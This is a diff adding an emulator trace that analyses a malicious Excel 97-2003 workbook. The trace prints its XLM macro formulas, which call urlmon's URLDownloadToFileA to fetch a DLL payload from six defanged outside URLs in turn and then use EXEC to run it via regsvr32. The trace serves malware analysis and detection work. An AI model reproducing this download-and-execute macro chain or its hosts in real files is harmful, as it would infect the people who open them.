@@ -1,0 +1,24 @@
+== Unified Trace ==
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: FRHJDJDJ!F3
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: FRHJDJDJ!F3
+XLM:F10                                          , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""hxxps[:]//www[.]itesmeitic[.]com/term/IFjx5ElE0ldr8wDDHjub/"",""..\wurod[.]ocx"",0,0)",F12)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"hxxps[:]//www[.]itesmeitic[.]com/term/IFjx5ElE0ldr8wDDHjub/","..\wurod[.]ocx",0,0) -> 0 [PartialEvaluation]
+XLM:F10                                          , FullEvaluation    , FORMULA("=IF(HRHRE1<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""hxxps[:]//www[.]ingonherbal[.]com/application/PhEbceg4Tx/"",""..\wurod[.]ocx"",0,0))",F14)
+XLM:F10                                          , FullEvaluation    , FORMULA("=IF(HRHRE2<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""hxxp[:]//ftp[.]colibriconstruction[.]net/cc/KHieqeOsagkmlGIuXc56/"",""..\wurod[.]ocx"",0,0))",F16)
+XLM:F10                                          , FullEvaluation    , FORMULA("=IF(HRHRE3<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""hxxp[:]//commune-ariana[.]tn/sites/3BvaCmo/"",""..\wurod[.]ocx"",0,0))",F18)
+XLM:F10                                          , FullEvaluation    , FORMULA("=IF(HRHRE4<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""hxxp[:]//dmaicinnovations[.]com/Swift-5.0.2/jEtePB/"",""..\wurod[.]ocx"",0,0))",F20)
+XLM:F10                                          , FullEvaluation    , FORMULA("=IF(HRHRE5<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""hxxps[:]//drcreative[.]cz/images/DwThyQntyImCHk0tpba/"",""..\wurod[.]ocx"",0,0))",F22)
+XLM:F10                                          , FullEvaluation    , FORMULA("=IF(HRHRE6<0, CLOSE(0),)",F26)
+XLM:F10                                          , FullEvaluation    , FORMULA("=EXEC(""C:\Windows\System32\re[g]svr32[.]exe ..\wurod[.]ocx"")",F28)
+XLM:F10                                          , FullEvaluation    , FORMULA("=RETURN()",F32)
+XLM:F10                                          , FullEvaluation    , false
+XLM:F12                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"hxxps[:]//www[.]itesmeitic[.]com/term/IFjx5ElE0ldr8wDDHjub/","..\wurod[.]ocx",0,0)
+XLM:F14                                          , FullEvaluation    , IF(HRHRE1<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"hxxps[:]//www[.]ingonherbal[.]com/application/PhEbceg4Tx/","..\wurod[.]ocx",0,0))
+XLM:F16                                          , FullEvaluation    , IF(HRHRE2<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"hxxp[:]//ftp[.]colibriconstruction[.]net/cc/KHieqeOsagkmlGIuXc56/","..\wurod[.]ocx",0,0))
+XLM:F18                                          , FullEvaluation    , IF(HRHRE3<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"hxxp[:]//commune-ariana[.]tn/sites/3BvaCmo/","..\wurod[.]ocx",0,0))
+XLM:F20                                          , FullEvaluation    , IF(HRHRE4<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"hxxp[:]//dmaicinnovations[.]com/Swift-5.0.2/jEtePB/","..\wurod[.]ocx",0,0))
+XLM:F22                                          , FullEvaluation    , IF(HRHRE5<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"hxxps[:]//drcreative[.]cz/images/DwThyQntyImCHk0tpba/","..\wurod[.]ocx",0,0))
+XLM:F26                                          , FullEvaluation    , IF(HRHRE6<0,CLOSE(0),)
+XLM:F28                                          , HostAction        , EXEC("C:\Windows\System32\re[g]svr32[.]exe ..\wurod[.]ocx")
+XLM:F32                                          , FullEvaluation    , RETURN()
